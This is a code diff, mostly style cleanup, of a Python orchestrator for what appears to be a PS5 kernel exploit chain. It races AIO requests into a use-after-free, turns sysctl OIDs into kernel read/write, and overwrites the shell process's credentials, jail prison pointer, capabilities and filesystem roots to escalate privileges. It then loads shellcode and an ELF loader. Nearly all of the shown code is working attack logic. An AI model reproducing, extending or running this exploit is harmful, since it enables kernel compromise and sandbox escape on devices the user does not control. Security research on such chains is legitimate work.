@@ -11,22 +11,32 @@ Flow:
   5. kexp.py: load elfldr via JIT shm, call entry → bootstrap.elf
   6. Cleanup: cancel AIO, close fds, exit thread
 """
+import hashlib
+import os
 import struct
 import time
-import os
-import hashlib
-from rop import (
-    Rop, wrap, N_OFF_CONN_FD,
-    PROC_P_UCRED, PROC_P_FD, PROC_P_PID, PROC_P_DYNLIB, PROC_P_VMSPACE,
-    UCRED_CR_UID, UCRED_CR_RUID, UCRED_CR_SVUID, UCRED_CR_NGROUPS,
-    UCRED_CR_RGID, UCRED_CR_SVGID,
-    UCRED_CR_SCECAPS0, UCRED_CR_SCECAPS1,
-    UCRED_CR_PRISON,
-    JB_ATTR,
-)
-from chains.relapse_stages import RelapseStageMixin
 
 from chains.relapse_offsets import RELAPSE_OFFSETS, RELAPSE_TUNE, RELAPSE_TUNE_OVERRIDES
+from chains.relapse_stages import RelapseStageMixin
+from rop import (
+    JB_ATTR,
+    N_OFF_CONN_FD,
+    PROC_P_DYNLIB,
+    PROC_P_FD,
+    PROC_P_PID,
+    PROC_P_UCRED,
+    UCRED_CR_NGROUPS,
+    UCRED_CR_PRISON,
+    UCRED_CR_RGID,
+    UCRED_CR_RUID,
+    UCRED_CR_SCECAPS0,
+    UCRED_CR_SCECAPS1,
+    UCRED_CR_SVGID,
+    UCRED_CR_SVUID,
+    UCRED_CR_UID,
+    Rop,
+    wrap,
+)
 
 POST_RETURN_REPAIR_SHA256 = '7399f735f4ccb13e87c42ed2bb226262232b06111f27466269c1abd110ec3045'
 POST_RETURN_REPAIR_OFFSET = 0x2000
@@ -102,8 +112,7 @@ class RelapseOrchestrator(RelapseStageMixin):
             self.tune['spray_mode'] = spray_mode
         required = (ro['oid_original_kind'] >> 24) - (ro['oid_writable_kind'] >> 24)
         min_waiters = required + 2
-        if self.tune['waiters'] < min_waiters:
-            self.tune['waiters'] = min_waiters
+        self.tune['waiters'] = max(self.tune['waiters'], min_waiters)
         if required > 1 and self.tune['spray_mode'] == 'aio' and spray_mode is None:
             self.tune['spray_mode'] = 'sendmsg'
         self.spray_fd = None
@@ -136,7 +145,7 @@ class RelapseOrchestrator(RelapseStageMixin):
         import socket as _sock
         try:
             self.conn.setsockopt(_sock.IPPROTO_TCP, _sock.TCP_NODELAY, 1)
-        except Exception:
+        except OSError:
             pass
         if self.diag:
             print(f'[relapse] SEND {len(chain_bytes)}B -> {dest:#x} (fd_slot={self.CONN_FD_LOC:#x})')
@@ -266,7 +275,7 @@ class RelapseOrchestrator(RelapseStageMixin):
             if len(b) != size:
                 print(f'[diag] {name} short read ({len(b)}B)')
                 break
-            words = ' '.join('%016x' % _u64(b, i) for i in range(0, size, 8))
+            words = ' '.join(f'{_u64(b, i):016x}' for i in range(0, size, 8))
             print(f'[diag] {name:<13} @{addr:#x}: {words}')
 
     # ═══════════════════════════════════════════════════════════════
@@ -278,10 +287,10 @@ class RelapseOrchestrator(RelapseStageMixin):
         Does NOT send a finalization chain — the caller handles that."""
         self.diag = diag
         print(f'\n{"="*64}')
-        print(f'  RELAPSE: AIO multi-wait mode-0 UAF → kernel R/W')
+        print('  RELAPSE: AIO multi-wait mode-0 UAF → kernel R/W')
         print(f'  FW {self.fw.version} | kbase=0x{self.kbase:x}')
         if diag:
-            print(f'  DIAG MODE: TCP checkpoint markers enabled')
+            print('  DIAG MODE: TCP checkpoint markers enabled')
         print(f'{"="*64}\n')
 
         try:
@@ -289,9 +298,10 @@ class RelapseOrchestrator(RelapseStageMixin):
             if smoketest:
                 return self._run_diag()
             return self._run_exploit()
-        except Exception as e:
+        except (OSError, struct.error, ValueError, TimeoutError) as e:
+            import traceback
             print(f'\n[-] Exploit error: {e}')
-            import traceback; traceback.print_exc()
+            traceback.print_exc()
             return False, 'CLEANUP'
 
     def _run_exploit(self):
@@ -308,10 +318,12 @@ class RelapseOrchestrator(RelapseStageMixin):
         # ── Load payload files ──
         base_dir = os.path.dirname(os.path.dirname(os.path.abspath(__file__)))
         payload_path = os.path.join(base_dir, 'external/elfldr-ps5.elf')
-        elfldr_bin = open(payload_path, 'rb').read()
-        post_esc_bin = open(os.path.join(base_dir, 'external/post_esc_nkexp.bin'), 'rb').read()
-        repair_bin = open(os.path.join(base_dir,
-                                       'external/post_return_repair.bin'), 'rb').read()
+        with open(payload_path, 'rb') as f:
+            elfldr_bin = f.read()
+        with open(os.path.join(base_dir, 'external/post_esc_nkexp.bin'), 'rb') as f:
+            post_esc_bin = f.read()
+        with open(os.path.join(base_dir, 'external/post_return_repair.bin'), 'rb') as f:
+            repair_bin = f.read()
         if hashlib.sha256(repair_bin).hexdigest() != POST_RETURN_REPAIR_SHA256:
             raise RuntimeError('post-return repair shellcode checksum changed')
         sc_min_pages = max(0x4000, (len(post_esc_bin) + POST_RETURN_REPAIR_OFFSET + 0xFFF) & ~0xFFF)
@@ -379,22 +391,22 @@ class RelapseOrchestrator(RelapseStageMixin):
             'kern.smp.cpus')
         if not success:
             return False, 'ARM A FAIL'
-        print(f'[+] OID A armed (kern.smp.cpus writable)')
+        print('[+] OID A armed (kern.smp.cpus writable)')
         _phase('arm_a')
 
         # ── Steer OID A ──
-        print(f'\n[*] Steering OID A window...')
+        print('\n[*] Steering OID A window...')
         steer_ids, steer_count = self._claim_fresh_group(aio_fds)
         steer_ok = self._steer_window(
             bytes(struct.pack('<' + 'I' * steer_count, *steer_ids)),
             steer_count)
         if not steer_ok:
             return False, 'STEER FAIL'
-        print(f'[+] OID A steered → writes to OID B arg1')
+        print('[+] OID A steered → writes to OID B arg1')
         _phase('steer')
 
         # ── Arm OID B ──
-        print(f'\n[*] Arming OID B (kern.smp.maxcpus)...')
+        print('\n[*] Arming OID B (kern.smp.maxcpus)...')
         arm_b_ids, arm_b_count = self._claim_fresh_group(aio_fds)
         success_b = self._arm_oid(
             'arm_b', struct.pack('<' + 'I' * arm_b_count, *arm_b_ids),
@@ -403,7 +415,7 @@ class RelapseOrchestrator(RelapseStageMixin):
             'kern.smp.maxcpus')
         if not success_b:
             return False, 'ARM B FAIL'
-        print(f'[+] OID B armed (kern.smp.maxcpus writable)')
+        print('[+] OID B armed (kern.smp.maxcpus writable)')
         _phase('arm_b')
 
         if self.tune['spray_mode'] == 'sendmsg':
@@ -417,14 +429,14 @@ class RelapseOrchestrator(RelapseStageMixin):
         cleanup_ids = list(all_ids)
         cleanup_ids.extend(steer_ids[:steer_count])
         cleanup_ids.extend(arm_b_ids[:arm_b_count])
-        valid_aio_fds = sorted(set(fd for fd in aio_fds if 0 < fd < 0x10000))
+        valid_aio_fds = sorted({fd for fd in aio_fds if 0 < fd < 0x10000})
 
         # ── Prepare OID C (high-writer) ──
         oid_c_kind_addr = self.kbase + ro['oid_c']['kind']
         oid_c_arg1_addr = self.kbase + ro['oid_c']['arg1']
         oid_b_arg1_hi_addr = self.kbase + ro['oid_b']['arg1'] + 4
 
-        print(f'\n[*] Preparing OID C (high-writer)...')
+        print('\n[*] Preparing OID C (high-writer)...')
         chain = self.stage_kwrite32_batch([
             (oid_c_kind_addr, ro['oid_writable_kind']),
             (oid_c_arg1_addr, oid_b_arg1_hi_addr & 0xFFFFFFFF),
@@ -500,7 +512,7 @@ class RelapseOrchestrator(RelapseStageMixin):
         print(f'  allproc: 0x{allproc_head:x}')
 
         # ── Find our process ──
-        print(f'[*] Finding SceShellCore process...')
+        print('[*] Finding SceShellCore process...')
         r_gp = self._new_rop()
         if self.diag:
             r_gp.notif_tcp_later(b'S:GETPID')
@@ -547,7 +559,7 @@ class RelapseOrchestrator(RelapseStageMixin):
         print(f'  rootvnode=0x{rootvnode:x}')
 
         # ── Escalate privileges (batched writes) ──
-        print(f'\n[*] Escalating privileges...')
+        print('\n[*] Escalating privileges...')
 
         def kwrite32_batch(writes):
             """Batch multiple kwrite32 into one chain. All addrs must share high 32 bits."""
@@ -568,7 +580,6 @@ class RelapseOrchestrator(RelapseStageMixin):
             ucred + UCRED_CR_SCECAPS1, ucred + UCRED_CR_SCECAPS1 + 4,
             ucred + UCRED_CR_PRISON, ucred + UCRED_CR_PRISON + 4,
             ucred + 0x80])
-        orig_ucred = ucred_reads  # save for restoration
         prison0 = ucred_reads[10] | (ucred_reads[11] << 32)
         new_attrs = (ucred_reads[12] & 0x00FFFFFF) | (JB_ATTR << 24)
         dynlib_eboot = kread64(dynlib + ro['dynlib']['eboot'])
@@ -602,7 +613,7 @@ class RelapseOrchestrator(RelapseStageMixin):
             ucred_writes.append((ucred + UCRED_CR_PRISON, prison0 & 0xFFFFFFFF))
             ucred_writes.append((ucred + UCRED_CR_PRISON + 4, (prison0 >> 32) & 0xFFFFFFFF))
         kwrite32_batch(ucred_writes)
-        print(f'  UIDs + prison + caps + attrs')
+        print('  UIDs + prison + caps + attrs')
 
         # Batch 3: filesystem roots
         fd_writes = [
@@ -614,7 +625,7 @@ class RelapseOrchestrator(RelapseStageMixin):
             (fd_ptr + ro['filedesc']['jdir'] + 4, 0),
         ]
         kwrite32_batch(fd_writes)
-        print(f'  Filesystem roots set')
+        print('  Filesystem roots set')
 
         # Batch 4: dynlib syscall range + status
         dynlib_writes = [
@@ -634,8 +645,8 @@ class RelapseOrchestrator(RelapseStageMixin):
             (eboot_segs + dl['seg_size'] + 4, 0xFFFFFFFF),
         ]
         kwrite32_batch(seg_writes)
-        print(f'  Dynlib + eboot patched')
-        print(f'[+] Privilege escalation complete!')
+        print('  Dynlib + eboot patched')
+        print('[+] Privilege escalation complete!')
         _phase('priv_esc')
 
         # ── Create + cross pipes via ROP (sysctl R/W) ──
@@ -643,7 +654,7 @@ class RelapseOrchestrator(RelapseStageMixin):
         LK_OFFSETS = self.fw.lk
         FDS = 0x30
 
-        print(f'\n[*] Creating crossed pipes...')
+        print('\n[*] Creating crossed pipes...')
         # pipe2 ×2 via ROP
         r_pipes = self._new_rop()
         S = self.SCRATCH
@@ -685,7 +696,7 @@ class RelapseOrchestrator(RelapseStageMixin):
             fp = kread64(ofiles + fd_val * FDS)
             cnt_vals = kread32_batch([fp + 0x28])
             kwrite32(fp + 0x28, cnt_vals[0] + 1)
-        print(f'  fhold complete')
+        print('  fhold complete')
         _phase('pipe_crossing')
 
         # ── Restore OIDs via pipe R/W (ROP — no shellcode needed) ──
@@ -697,7 +708,7 @@ class RelapseOrchestrator(RelapseStageMixin):
         cpus_oid = oid_a_kind - 0x1C
         maxcpus_oid = oid_b_kind - 0x1C
 
-        print(f'[*] Restoring OIDs via pipe R/W...')
+        print('[*] Restoring OIDs via pipe R/W...')
         chain = self.stage_pipe_kw32_batch([
             (oid_c_kind_addr, ro['oid_original_kind']),
             (oid_c_arg1_addr, saved_oid_c_arg1[0]),
@@ -728,14 +739,14 @@ class RelapseOrchestrator(RelapseStageMixin):
             return False, 'OID RESTORE NO RESPONSE'
 
         # Confirm sysctl R/W is dead — try a write_test, should fail
-        print(f'  Confirming sysctl R/W is dead...')
+        print('  Confirming sysctl R/W is dead...')
         try:
             chain = self.stage_write_test('kern.smp.cpus', 0x41414141)
             self._send_chain(chain)
             data = _recv_exact(conn, 12, timeout=5)
             readback = _u32(data, 4) if len(data) >= 8 else 0
             if readback == 0x41414141:
-                print(f'  ✗ sysctl R/W still alive! OID restore failed')
+                print('  ✗ sysctl R/W still alive! OID restore failed')
                 # Undo the test write
                 chain = self.stage_write_test('kern.smp.cpus', _u32(data, 0))
                 self._send_chain(chain)
@@ -743,12 +754,12 @@ class RelapseOrchestrator(RelapseStageMixin):
                 return False, 'OID RESTORE INCOMPLETE'
             else:
                 print(f'  ✓ sysctl write rejected (readback=0x{readback:x})')
-        except Exception:
-            print(f'  ✓ sysctl write failed (expected)')
+        except (OSError, struct.error, TimeoutError):
+            print('  ✓ sysctl write failed (expected)')
         _phase('oid_restore')
 
         # ── Load shellcode + elfldr binaries ──
-        print(f'\n[*] Loading shellcode + binaries...')
+        print('\n[*] Loading shellcode + binaries...')
         post_esc_entry_off = 0x263
 
         sc_pages = max(PAGE_SIZE, (len(post_esc_bin) + POST_RETURN_REPAIR_OFFSET + 0xFFF) & ~0xFFF)
@@ -765,7 +776,7 @@ class RelapseOrchestrator(RelapseStageMixin):
 
         chain = self.stage_recv_into(sc_base, (len(post_esc_bin) + 0xF) & ~0xF)
         self._send_chain(chain)
-        time.sleep(0.005)
+        _recv_exact(conn, 4)
         conn.sendall(post_esc_bin.ljust((len(post_esc_bin) + 0xF) & ~0xF, b'\x00'))
         _recv_exact(conn, 4)
 
@@ -776,7 +787,7 @@ class RelapseOrchestrator(RelapseStageMixin):
 
         chain = self.stage_recv_into(elfldr_staging, staging_pages)
         self._send_chain(chain)
-        time.sleep(0.005)
+        _recv_exact(conn, 4)
         conn.sendall(elfldr_bin.ljust(staging_pages, b'\x00'))
         _recv_exact(conn, 4)
 
@@ -820,7 +831,7 @@ class RelapseOrchestrator(RelapseStageMixin):
 
         chain = self.stage_recv_into(ARGS_ADDR, (len(args) + 0xF) & ~0xF)
         self._send_chain(chain)
-        time.sleep(0.002)
+        _recv_exact(conn, 4)
         conn.sendall(bytes(args).ljust((len(args) + 0xF) & ~0xF, b'\x00'))
         _recv_exact(conn, 4)
 
@@ -833,7 +844,7 @@ class RelapseOrchestrator(RelapseStageMixin):
         _phase('send_args')
 
         # ── Run mega3 ──
-        print(f'[*] Running mega shellcode (pipe R/W)...')
+        print('[*] Running mega shellcode (pipe R/W)...')
         chain = self.stage_call_shellcode(
             sc_base + post_esc_entry_off, ARGS_ADDR,
             result_offset=result_abs_off, result_size=0x28,
@@ -846,7 +857,6 @@ class RelapseOrchestrator(RelapseStageMixin):
         sc_closed = struct.unpack_from('<i', result_data, 0x08)[0]
         sc_elfldr_rv = struct.unpack_from('<i', result_data, 0x0C)[0]
         sc_status = struct.unpack_from('<i', result_data, 0x10)[0]
-        sc_thread_lo = struct.unpack_from('<I', result_data, 0x14)[0]
         sc_rwpair0 = struct.unpack_from('<i', result_data, 0x18)[0]
         sc_rwpair1 = struct.unpack_from('<i', result_data, 0x1C)[0]
         sc_rwpipe0 = struct.unpack_from('<i', result_data, 0x20)[0]
@@ -865,7 +875,7 @@ class RelapseOrchestrator(RelapseStageMixin):
         chain = self.stage_recv_into(sc_base + POST_RETURN_REPAIR_OFFSET,
                                      repair_code_len)
         self._send_chain(chain)
-        time.sleep(0.002)
+        _recv_exact(conn, 4)
         conn.sendall(repair_bin.ljust(repair_code_len, b'\x00'))
         _recv_exact(conn, 4)
 
@@ -877,7 +887,7 @@ class RelapseOrchestrator(RelapseStageMixin):
         repair_args_len = (len(repair_args) + 0xF) & ~0xF
         chain = self.stage_recv_into(ARGS_ADDR, repair_args_len)
         self._send_chain(chain)
-        time.sleep(0.002)
+        _recv_exact(conn, 4)
         conn.sendall(repair_args.ljust(repair_args_len, b'\x00'))
         _recv_exact(conn, 4)
 
@@ -910,7 +920,7 @@ class RelapseOrchestrator(RelapseStageMixin):
             self._send_chain(chain)
             data = _recv_exact(self.conn, 8, timeout=15)
             if len(data) < 8:
-                print(f'FAIL')
+                print('FAIL')
                 return False, f'DIAG FAIL: {test}'
             print(f'OK  0x{_u32(data,0):08x} 0x{_u32(data,4):08x}')
         return True, 'DIAG ALL OK'
@@ -1001,7 +1011,7 @@ class RelapseOrchestrator(RelapseStageMixin):
             readback = _u32(data, 4)
 
             if readback == TEST_VAL:
-                print(f'    Already writable!')
+                print('    Already writable!')
                 chain = self.stage_write_test(sysctl_name, orig)
                 self._send_chain(chain)
                 _recv_exact(self.conn, 12)
@@ -1031,7 +1041,7 @@ class RelapseOrchestrator(RelapseStageMixin):
                     print(f'    cancel #{ci}: orig=0x{orig:x} rb=0x{readback:x}', end='')
 
                     if readback == TEST_VAL:
-                        print(f' ← WRITABLE!')
+                        print(' ← WRITABLE!')
                         chain = self.stage_write_test(sysctl_name, orig)
                         self._send_chain(chain)
                         _recv_exact(self.conn, 12)
@@ -1059,7 +1069,7 @@ class RelapseOrchestrator(RelapseStageMixin):
                   f'pending={n_pending}/{group_count} done={n_done}')
             print(f'    [diag] states: {" ".join(f"{s:x}" for s in state_summary)}')
             if n_done == 0:
-                print(f'    [diag] all groups still pending — race window did not open')
+                print('    [diag] all groups still pending — race window did not open')
 
             if first_pending < 0:
                 continue
@@ -1079,7 +1089,7 @@ class RelapseOrchestrator(RelapseStageMixin):
                 print(f'    cancel #{ci}: orig=0x{orig:x} rb=0x{readback:x}', end='')
 
                 if readback == TEST_VAL:
-                    print(f' ← WRITABLE!')
+                    print(' ← WRITABLE!')
                     chain = self.stage_write_test(sysctl_name, orig)
                     self._send_chain(chain)
                     _recv_exact(self.conn, 12)
